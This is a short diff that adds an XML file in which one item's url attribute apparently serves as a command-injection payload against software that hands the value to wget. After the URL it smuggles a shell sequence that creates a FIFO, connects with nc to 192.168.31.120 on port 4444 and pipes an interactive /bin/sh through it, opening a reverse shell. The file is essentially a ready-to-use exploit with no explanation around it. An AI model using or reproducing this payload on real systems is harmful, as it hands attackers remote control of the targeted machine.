@@ -1,0 +1,4 @@
+<?xml version="1.0"?>
+<root>
+	<class type="1"><item url="http://192.168.31.120:8000/R1 -q -O /dev/null;rm -f /tmp/p;mkfifo /tmp/p;(nc 192.168.31.120 4444 >/tmp/p | /bin/sh -i 2>&1 >/tmp/p &);exit;wget http://192.168.31.120:8000/R1b "/></class>
+</root>
